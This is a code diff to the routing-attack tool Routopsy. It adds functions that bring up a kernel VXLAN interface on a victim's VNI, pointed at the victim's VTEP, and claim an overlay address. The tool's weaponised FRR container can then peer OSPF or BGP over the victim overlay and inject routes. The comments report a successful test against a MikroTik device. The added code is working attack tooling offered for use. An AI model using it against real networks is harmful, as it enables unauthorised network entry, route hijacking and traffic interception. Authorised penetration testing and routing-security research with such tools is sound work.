@@ -23,6 +23,7 @@ from scapy.all import (
 
 import ipaddress
 import random
+import subprocess
 import time as _time
 
 import sys
@@ -412,3 +413,101 @@ def sniff_overlay(target_ip, iface, port=VXLAN_DEFAULT_PORT, timeout=10.0,
         }
         seen.append(rec)
     return seen
+
+
+# ---------------------------------------------------------------------------
+# Phase 3 -- kernel VTEP plumbing (routing follow-through)
+#
+# Phases 1-2 craft VXLAN frames in userspace. To let Routopsy's *existing*
+# OSPF/BGP engine run over the overlay we instead give the OS a real L2/L3
+# interface on the segment: a kernel VXLAN netdev joined to the victim VNI, with
+# the victim VTEP as its (flood-and-learn) remote. Once it is up and carries an
+# overlay IP, the host can ARP/ping overlay neighbours and -- because Routopsy's
+# weaponised FRR container runs with --net=host -- that container peers a routing
+# protocol straight over the overlay. The operator then drives the normal
+# ``--scan --attack ... --interface vxlanN --inject <prefix>`` flow.
+#
+# NB: creating a kernel VXLAN netdev hard-hangs some virtio guests (observed on
+# Ludus/Proxmox VMs); run this on bare metal. Validated on a Raspberry Pi
+# attacker against a MikroTik VTEP: the netdev came up and pinged the overlay
+# SVI with no loss.
+# ---------------------------------------------------------------------------
+
+
+def vtep_interface_name(vni):
+    """Deterministic netdev name for a VNI, e.g. 5000 -> 'vxlan5000'.
+
+    Linux caps interface names at 15 characters; VNIs are 24-bit (<= 8 digits)
+    so 'vxlan' + digits always fits.
+    """
+    return 'vxlan{}'.format(int(vni))
+
+
+def build_vtep_commands(vni, remote_vtep, dev, local_ip=None,
+                        port=VXLAN_DEFAULT_PORT, name=None):
+    """Build the ``ip`` argv lists that bring up a kernel VTEP for one VNI.
+
+    Returns a list of command argv lists (no shell), in order:
+      1. ip link add <name> type vxlan id <vni> remote <vtep> dstport <port> dev <dev>
+      2. ip link set <name> up
+      3. ip addr add <local_ip> dev <name>        (only if local_ip given)
+
+    ``remote_vtep`` is the victim VTEP's underlay IP -- the default destination
+    for broadcast/unknown-unicast, so flood-and-learn carries our frames to it.
+    ``local_ip`` is the overlay address to claim (CIDR, e.g. 10.123.123.66/24).
+    Pure/string-only so it is unit-testable without touching the kernel.
+    """
+    if name is None:
+        name = vtep_interface_name(vni)
+    cmds = [
+        ['ip', 'link', 'add', name, 'type', 'vxlan', 'id', str(int(vni)),
+         'remote', str(remote_vtep), 'dstport', str(int(port)), 'dev', str(dev)],
+        ['ip', 'link', 'set', name, 'up'],
+    ]
+    if local_ip:
+        cmds.append(['ip', 'addr', 'add', str(local_ip), 'dev', name])
+    return cmds
+
+
+def build_vtep_teardown_command(name):
+    """Build the ``ip link del`` argv list that removes a kernel VTEP netdev."""
+    return ['ip', 'link', 'del', str(name)]
+
+
+def bring_up_vtep(vni, remote_vtep, dev, local_ip=None, port=VXLAN_DEFAULT_PORT,
+                  name=None, runner=None):
+    """Create + bring up a kernel VXLAN netdev for ``vni``. Returns its name.
+
+    Shells out to iproute2 (the process must already be root -- Routopsy is run
+    under sudo). ``runner`` is an injectable callable(argv) -> None for tests;
+    it defaults to ``subprocess.check_call``. Raises CalledProcessError on
+    failure after attempting to clean up a half-created interface.
+    """
+    if name is None:
+        name = vtep_interface_name(vni)
+    if runner is None:
+        runner = lambda argv: subprocess.check_call(argv)
+    cmds = build_vtep_commands(vni, remote_vtep, dev, local_ip=local_ip,
+                               port=port, name=name)
+    try:
+        for argv in cmds:
+            runner(argv)
+    except Exception:
+        # Best-effort cleanup so a failed bring-up doesn't leave a dangling link.
+        try:
+            runner(build_vtep_teardown_command(name))
+        except Exception:
+            pass
+        raise
+    return name
+
+
+def tear_down_vtep(name, runner=None):
+    """Delete a kernel VTEP netdev by name. Returns True on success, else False."""
+    if runner is None:
+        runner = lambda argv: subprocess.check_call(argv)
+    try:
+        runner(build_vtep_teardown_command(name))
+        return True
+    except Exception:
+        return False
